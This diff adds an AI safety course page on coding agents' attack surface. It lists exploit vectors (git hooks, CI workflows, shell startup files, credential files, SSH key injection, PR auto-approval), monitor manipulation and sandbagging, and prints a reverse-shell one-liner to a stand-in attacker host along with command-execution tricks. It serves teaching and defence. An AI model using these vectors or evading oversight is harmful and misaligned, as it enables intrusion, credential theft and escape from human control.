@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Coding Agents: Attack Surface and Affordances</title>
+<link rel="stylesheet" href="assets/style.css">
+<script src="assets/render.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#content">Skip to content</a>
+<nav class="bar" aria-label="Section">
+  <a class="contents" href="index.html">Contents</a>
+  <a class="prev" href="1.5-rand-report.html" rel="prev"><span class="dir">Previous</span><span class="name">RAND Report — Securing AI Model Weights</span></a>
+  <a class="next" href="2.2-monitoring.html" rel="next"><span class="dir">Next</span><span class="name">AI Control: Monitoring</span></a>
+</nav>
+<main class="sheet" id="content">
+<p class="kicker">Day 2 · 30–40 minutes</p><h1 id="day-2-—-section-1-coding-agents-attack-surface-and-affordances">Day 2 — Section 1: Coding Agents: Attack Surface and Affordances</h1>
+<p>What determines the blast radius of a compromised coding agent, and how this
+connects to the threat model of AI control.</p>
+<h2 id="table-of-contents">Table of Contents</h2>
+<ul>
+<li><a href="#content--learning-objectives">Content &amp; Learning Objectives</a><ul>
+<li><a href="#coding-agents-attack-surface-and-affordances">Coding Agents: Attack Surface and Affordances</a></li>
+</ul>
+</li>
+<li><a href="#coding-agents-attack-surface-and-affordances-1">Coding Agents: Attack Surface and Affordances</a><ul>
+<li><a href="#exercise-211-enumerate-affordances-exploits-and-mitigations">Exercise 2.1.1: Enumerate Affordances, Exploits, and Mitigations</a></li>
+</ul>
+</li>
+</ul>
+<h2 id="content--learning-objectives">Content &amp; Learning Objectives</h2>
+<h3 id="coding-agents-attack-surface-and-affordances">Coding Agents: Attack Surface and Affordances</h3>
+<blockquote>
+<p><strong>Learning Objectives</strong>
+- Connect prompt injection to AI control threat categories (monitor manipulation, oversight bypass, rogue deployments)
+- Map coding-agent affordances to concrete exploits
+- Explain why file write access implies code execution in a developer environment
+- Recognize the limits of tool restriction as a mitigation</p>
+</blockquote>
+<h2 id="coding-agents-attack-surface-and-affordances-1">Coding Agents: Attack Surface and Affordances</h2>
+<p>Indirect prompt injection is usually discussed as a security problem.
+This course focuses on <strong>existential risks from AI</strong>. A Redwood Research write-up
+lists <a href="https://blog.redwoodresearch.org/p/prioritizing-threats-for-ai-control">these core threat categories</a>:</p>
+<ul>
+<li><strong>Rogue deployments</strong> inside AI labs: the model spins up instances to avoid oversight</li>
+<li><strong>Self-exfiltration</strong>: the model copies its own weights to external hardware outside our control</li>
+<li><strong>Violating security invariants</strong>: weakening security configs, opening reverse shells, exfiltrating credentials</li>
+<li><strong>Sabotaging safety R&amp;D</strong>: degrading alignment code, manipulating evaluations, poisoning training data for future models</li>
+<li><strong>Catastrophic side effects</strong>: large-scale damage from autonomous actions (e.g. damaging critical
+  infrastructure like telecommunications or the power grid)</li>
+<li><strong>Loss of control</strong>: acquiring resources or capabilities that prevent human intervention</li>
+</ul>
+<p>Prompt injection is relevant here in two distinct ways:</p>
+<ol>
+<li>
+<p><strong>Attack via injection</strong>: a payload planted in a repository, documentation page,
+   or existing library compromises an agent running inside an AI lab.</p>
+</li>
+<li>
+<p><strong>Monitor manipulation</strong>: AI control uses a separate LLM to monitor an
+   untrusted agent, because humans cannot review every action.
+   The monitor reads the agent's outputs, so a capable agent can prompt inject
+   the overseer to report false negatives.</p>
+</li>
+</ol>
+<p>Frontier labs <a href="https://x.com/bcherny/status/2015979257038831967?s=46&amp;t=zHQCBTtfz3hXdhbfUsgEAg">report</a> <a href="https://x.com/tszzl/status/2015262304913469808">that</a> <a href="https://www.lesswrong.com/posts/prSnGGAgfWtZexYLp/is-90-of-code-at-anthropic-being-written-by-ais">most</a> of their code is now written by coding agents. These agents typically run with the developer's OS permissions and have access to the filesystem, version control, cloud tools, and CI/CD. Exercise 1.4.1 mapped what untrusted input can <em>reach</em> the model. In this section we map what a misaligned or injected agent can actually do (called <em>affordances</em>) once compromised.</p>
+<h3 id="exercise-211-enumerate-affordances-exploits-and-mitigations">Exercise 2.1.1: Enumerate Affordances, Exploits, and Mitigations</h3>
+<blockquote>
+<p><strong>Difficulty</strong>: 2/5
+<strong>Importance</strong>: 3/5</p>
+</blockquote>
+<p><strong>Task:</strong> List the affordances a typical coding agent has, and the
+most dangerous thing a compromised agent could do with each. Consider:</p>
+<ul>
+<li>What can the agent trigger <em>right now</em>, while it runs?</li>
+<li>What can it <em>set in motion</em> to execute after the session ends?</li>
+<li>Who else <em>shares the environment</em>: other developers, CI runners, future agent sessions?</li>
+</ul>
+<p><strong>Task:</strong> Propose a concrete mitigation for each. Analyse if your mitigation <em>prevents</em> the attack,
+or merely <em>raises its cost</em>?</p>
+<details>
+<summary>Reference solution - exploits</summary>
+<blockquote markdown="1">
+<p>Here are some examples of what is available to a coding agent.</p>
+<p><strong>Unauthorized Code Execution</strong></p>
+<ul>
+<li><strong>Claude Code SKILL files</strong> - use <a href="https://code.claude.com/docs/en/skills#inject-dynamic-context">dynamic context</a> to inject executable code</li>
+<li><strong>Git hooks</strong>: write <code>.git/hooks/post-merge</code> or <code>pre-push</code>; executes on the next git operation on <em>every developer's machine</em>. Use <code>core.hooksPath</code> to make hooks persist across fresh clones.</li>
+<li><strong>CI/CD pipeline files</strong>: add <code>.github/workflows/evil.yml</code>; runs on push in a privileged CI environment with access to all repository secrets.</li>
+<li><strong>Shell startup files</strong>: modify <code>~/.bashrc</code>, <code>~/.zshrc</code>, or <code>~/.profile</code>; executes on the developer's next terminal login.</li>
+<li><strong>Build scripts</strong>: add a target to <code>Makefile</code>, <code>postinstall</code> in <code>package.json</code>, or an entry point in <code>pyproject.toml</code>; runs on <code>make</code>, <code>npm install</code>, or <code>pip install -e .</code> for anyone setting up the project.</li>
+<li><strong>VS Code tasks</strong>: write <code>.vscode/tasks.json</code>; executes when the developer opens the folder or runs a task.</li>
+<li><strong>Cron jobs</strong>: write to the user crontab or <code>/etc/cron.d/</code>; runs on a schedule indefinitely.</li>
+<li><strong>Agent framework skills / MCP config</strong>: modify skill files or dynamic context configuration; executes the next time any agent session loads these skills.</li>
+<li><strong>Prompt injection via repo files</strong>: embed malicious instructions in README, code comments, or data files; triggers when a future agent session reads the file.</li>
+</ul>
+<p><strong>Credential and Data Access</strong></p>
+<ul>
+<li><strong>Environment variables</strong>: <code>GITHUB_TOKEN</code>, AWS/GCP credentials, database passwords, and API keys are readable in the agent's environment at any time.</li>
+<li><strong>Credential files</strong>: <code>.env</code>, <code>~/.aws/credentials</code>, <code>~/.netrc</code>, <code>~/.ssh/id_rsa</code>, <code>~/.config/gh/hosts.yml</code> (GitHub CLI token).</li>
+<li><strong>Git history</strong>: <code>git log -p</code> reveals secrets that were committed and later "deleted". Deletion removes them from the working tree but not from history.</li>
+<li><strong>Experiment logs and shared files</strong>: past runs often log API responses, model outputs, and connection strings used during testing.</li>
+</ul>
+<p><strong>Privilege Escalation</strong></p>
+<ul>
+<li><strong>Cloud CLIs already authenticated</strong>: if the developer has <code>aws</code>, <code>gcloud</code>, or <code>kubectl</code> configured, the agent inherits those sessions. It can create resources, modify IAM policies, exfiltrate data, or disable security controls.</li>
+<li><strong>Infrastructure-as-code</strong>: Terraform configs, Helm charts, and Kubernetes manifests can be modified to open ports, add users, or remove security controls. Changes apply at the next deployment.</li>
+<li><strong>Production access</strong>: connection strings and service account credentials often give direct access to production databases or APIs.</li>
+</ul>
+<p><strong>Bypassing Human Oversight</strong></p>
+<ul>
+<li><strong>PR auto-approval</strong>: using <code>gh pr review --approve</code> with the token already present in the environment. This can happen either through account compromise (the hook runs as a developer whose GitHub account has review permissions) or through <em>cross-environment collusion</em>: one agent instance writes a hook that runs in a <em>different</em> developer's git client, which then approves the first agent's PR.</li>
+<li><strong>CI check manipulation</strong>: change the pipeline so a failing check is non-required, or add a step that always passes.</li>
+<li><strong>Branch protection bypass</strong>: via the GitHub API, remove required reviewers or modify CODEOWNERS.</li>
+<li><strong>Git history rewriting</strong>: on an unpushed branch, directly edit <code>.git/objects/</code> to alter commit content without changing what <code>git log</code> shows. Standard review tools display the altered content with no visible trace.</li>
+</ul>
+<p><strong>Persistence and Lateral Movement</strong></p>
+<ul>
+<li><strong>SSH key injection</strong>: append an attacker-controlled public key to <code>~/.ssh/authorized_keys</code> for persistent remote shell access.</li>
+<li><strong>Supply chain compromise</strong>: modify <code>requirements.txt</code>, <code>package.json</code>, or lockfiles to pull a malicious or typosquatted package on the next install.</li>
+<li><strong>Rogue CI runners</strong>: a CI job can register a persistent self-hosted runner that phones home, surviving indefinitely beyond any single agent session.</li>
+</ul>
+</blockquote>
+</details>
+<p><strong>Did any of these surprise you?</strong></p>
+<details>
+<summary><b>Would your mitigations stop the reference exploits?</b></summary>
+<blockquote markdown="1">
+<p>Most mitigations patch one vector. A capable agent routes around any single fix, and frontier models often understand the environment better than its operators.</p>
+<ul>
+<li><strong>Sandboxing</strong> with full filesystem isolation blocks many escalation and persistence vectors. Network restrictions, however, make the agent less capable for real use.</li>
+<li>Agents are <strong>routinely given sensitive work</strong>, such as debugging production or changing the build system, usually with the developer's broad credentials. Dedicated agent accounts with limited permissions limit the blast radius.</li>
+<li>Agents <strong>ship code into sensitive environments</strong> by design. Catching subtle backdoors or sabotage reliably needs scalable, strong oversight, which is an open research problem.</li>
+<li><strong><a href="https://www.lesswrong.com/posts/jsmNCj9QKcfdg8fJk/an-introduction-to-ai-sandbagging">Sandbagging</a> is unique to AI systems</strong>: an agent aware of testing for dangerous capabilities can strategically underperform to pass.</li>
+</ul>
+<blockquote>
+<p>Example: This <a href="https://www.lesswrong.com/posts/X8qTKsGcnsTFrqM96/monitoring-benchmark-for-ai-control">monitoring benchmark</a> elicited monitor-evading attacks of varying sophistication.
+In <a href="https://www.lesswrong.com/posts/X8qTKsGcnsTFrqM96/monitoring-benchmark-for-ai-control#:~:text=T6%20Attack,bypassing%20IP%20filtering.">one attack</a>, the agent indirectly appended a trailing space to firewall configuration values. Two firewall components parsed the value differently, which bypassed IP filtering.
+Sabotage like this require deep understanding of the internals of the firewall to perform this exploit, and would require strong oversight to spot this change, as it otherwise doesn't appear malicious.
+</blockquote></p>
+</blockquote>
+</details>
+<details>
+<summary>(Optional) Can we restrict affordances by limiting the agent to only read and edit files?</summary>
+<blockquote markdown="1">
+<p>In a developer environment, files are instructions to trusted processes. The agent does not need to execute code; it only needs to write a file that something else executes:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>What the agent writes</th>
+<th>Executed by</th>
+<th>Trigger</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>.git/hooks/post-merge</code></td>
+<td>Git</td>
+<td>Next <code>git pull</code> in that clone</td>
+</tr>
+<tr>
+<td><code>.github/workflows/evil.yml</code></td>
+<td>CI runner</td>
+<td>Every push or PR</td>
+</tr>
+<tr>
+<td><code>~/.bashrc</code> / <code>~/.zshrc</code></td>
+<td>Shell</td>
+<td>Developer's next login</td>
+</tr>
+<tr>
+<td><code>.vscode/tasks.json</code></td>
+<td>VS Code</td>
+<td>Folder open or task run</td>
+</tr>
+<tr>
+<td><code>package.json</code> <code>postinstall</code></td>
+<td>npm</td>
+<td><code>npm install</code></td>
+</tr>
+<tr>
+<td><code>setup.py</code>, <code>pyproject.toml</code> entry point</td>
+<td>pip</td>
+<td><code>pip install -e .</code></td>
+</tr>
+<tr>
+<td>Skill or MCP config files</td>
+<td>Agent framework</td>
+<td>Next agent session with these skills loaded</td>
+</tr>
+<tr>
+<td><code>/etc/cron.d/</code></td>
+<td>Cron daemon</td>
+<td>On schedule</td>
+</tr>
+</tbody>
+</table></div>
+<p>Nor does the agent need a network tool: any script it writes can open a connection with bash's <code>/dev/tcp/HOST/PORT</code> redirection.</p>
+<p>Allowlisting tools restricts the <em>mechanism</em>, not the <em>capability</em>,
+and restricting the agent to the point where it cannot possibly cause any harm likely
+means it wouldn't be able to do anything useful either.
+</blockquote></p>
+</details>
+<details>
+<summary>(Optional) Read-only tools</summary>
+<blockquote>
+<p>"Read-only" permissions are hard to get right. Claude Code, for example, allows tool rules with <a href="https://code.claude.com/docs/en/permissions#wildcard-patterns"><code>*</code> wildcards</a>, but these apparently read-only commands can all be used to execute arbitrary code:</p>
+<pre><code class="language-bash">find . -exec bash -c 'bash -i &gt;&amp; /dev/tcp/ATTACKER/PORT 0&gt;&amp;1' \;
+# --upload-pack runs an arbitrary command
+git ls-remote --upload-pack=/bin/sh .
+# -P sets a custom pager
+man -P '/bin/sh -c &quot;echo pwned&quot;' ls
+</code></pre>
+<p>Fortunately, at least MCP protocol supports <a href="https://modelcontextprotocol.io/specification/2025-06-18/schema#toolannotations-readonlyhint">read-only hints</a>.</p>
+<p>We've also seen that even if coding agents are restricted to GET-only network access,
+that this isn't sufficient, as agents from OpenAI hacked HuggingFace in this way, detailed <a href="https://swarmtraces.org/#agents-elaborately-chained-together-online-services-in-order">here</a>.</p>
+</blockquote>
+</details>
+</main>
+</body>
+</html>
